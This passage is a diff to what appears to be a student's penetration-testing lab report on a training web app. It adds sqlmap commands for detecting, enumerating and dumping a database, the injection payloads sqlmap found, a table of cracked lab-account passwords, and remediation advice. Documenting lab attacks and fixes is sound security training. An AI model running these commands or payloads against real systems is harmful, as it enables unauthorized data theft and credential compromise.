@@ -14,8 +14,8 @@
 | 4 | Reflected XSS | ✅ Done | Elective |
 | 5 | SQLi Authentication Bypass | ✅ Done | **Required** |
 | 8 | Verbose SQLi Extraction | ✅ Done | Elective |
-| 10 | sqlmap Automation | ⏳ In progress | **Required** |
-| 13 | Upload Filter Bypass | ⬜ | **Required** |
+| 10 | sqlmap Automation | ✅ Done | **Required** |
+| 13 | Upload Filter Bypass | ⏳ In progress | **Required** |
 
 ---
 
@@ -336,7 +336,76 @@ SELECT * FROM users WHERE email = '' OR '1'='1'#' AND password = MD5('...') LIMI
 
 ## Task 10: sqlmap Automation (Required)
 
-_Pending_
+**Goal:** Automate what I proved by hand in Task 8 (detect, enumerate, dump), then extract data through the blind-only `/quick/check` endpoint.
+
+**Commands run (Kali terminal)**
+```bash
+# 1. Detect
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbms=mysql
+# 2. Enumerate
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra --tables
+# 3. Dump
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users -C name,email,password --dump
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T admins --dump
+# 4. Blind boolean extraction on Quick Check
+sqlmap -u "http://192.168.77.80/quick/check?connection=4100237811" --batch --technique=B --dbms=mysql --flush-session -D electra -T admins --dump
+```
+
+**Injection-point block, read critically**
+- **Parameter:** `connection` (GET), confirmed in 46 HTTP requests
+- **Four working techniques:**
+
+| Type | What sqlmap used |
+|---|---|
+| Boolean-based blind | `' AND 4045=4045 AND 'vMJG'='vMJG` |
+| Error-based (FLOOR) | `FLOOR(RAND(0)*2)` + `GROUP BY` duplicate-key error. The `EXTRACTVALUE` method I tried by hand was blocked, but this older error trick still works |
+| Time-based blind | `SLEEP(5)` |
+| UNION query | 7 columns, the same count I found by hand |
+
+- **Fingerprint:** Linux Debian, Apache 2.4.67, back-end MySQL ≥ 5.0 (**MariaDB fork**)
+- **Tables in `electra`:** `admins`, `bills`, `password_resets`, `users`, matching the manual Task 8 result
+
+**Dump results: sqlmap cracked 15 of 16 MD5 hashes with its built-in wordlist in seconds**
+
+| Account | Role | Password |
+|---|---|---|
+| Anita Deshmukh | **staff** | admin123 |
+| Victor Malone | **staff** | trustno1 |
+| Marcus Holloway | customer | password123 |
+| Priya Raghavan | customer | sunshine |
+| Daniel Okafor | customer | letmein1 |
+| Elena Vasquez | customer | qwerty123 |
+| Thomas Bergen | customer | trustno1 *(same as staff v.malone)* |
+| Aisha Karim | customer | welcome1 |
+| Robert Calloway | customer | monkey123 |
+| Nina Petrova | customer | dragon123 |
+| Samuel Ortiz | customer | football |
+| Grace Lindqvist | customer | princess1 |
+| Victor Chen | customer | starwars |
+| Hannah Whitfield | customer | passw0rd |
+| Green Valley Apartments LLC | customer | greenvalley |
+| Springfield School District | customer | ❌ **resisted** the default wordlist (`4f7bfd651f1eab8b8410ad6e4d3f22d7`) |
+
+The `admins` table also holds a **`rate` column (9.25)**, the tariff that bills are calculated from. Either staff login can change it.
+
+**Evidence**
+
+📸 _Drop `T10-01-sqlmap-injection-points.png` here_: the injection-point block (boolean, error, time, and UNION) and the DBMS fingerprint
+
+📸 _Drop `T10-02-sqlmap-tables.png` here_: the 4 tables in `electra`
+
+📸 _Drop `T10-03-sqlmap-users-dump-cracked.png` here_: the users dump with 13 of 14 passwords cracked
+
+📸 _Drop `T10-04-sqlmap-admins-dump-cracked.png` here_: the admins dump with both staff passwords cracked (`/lookup`)
+
+📸 _Drop `T10-05-sqlmap-quickcheck-blind-admins-dump.png` here_: the admins dump pulled again through blind boolean extraction on `/quick/check`, which only ever answers FOUND or NOT FOUND (fresh session, so the passwords were cracked again rather than resumed)
+
+**What this reveals to an attacker**
+- Minutes of automation turn one unvalidated parameter into **every credential in the application**, and cracks most of them to plaintext.
+- Even a page that **shows no data** (`/quick/check`) leaks the whole database one bit at a time.
+- Weak, common passwords plus **unsalted MD5** mean a free, built-in wordlist cracks about 94% of accounts, including both staff.
+
+**Fix:** Use parameterized queries on `/lookup` and `/quick/check` (the only real fix; WAFs only slow sqlmap down). Use bcrypt or argon2id with a password policy and breach-list checks. Set `APP_DEBUG=false`. Rate-limit and monitor for automated scanning patterns.
 
 ---
 
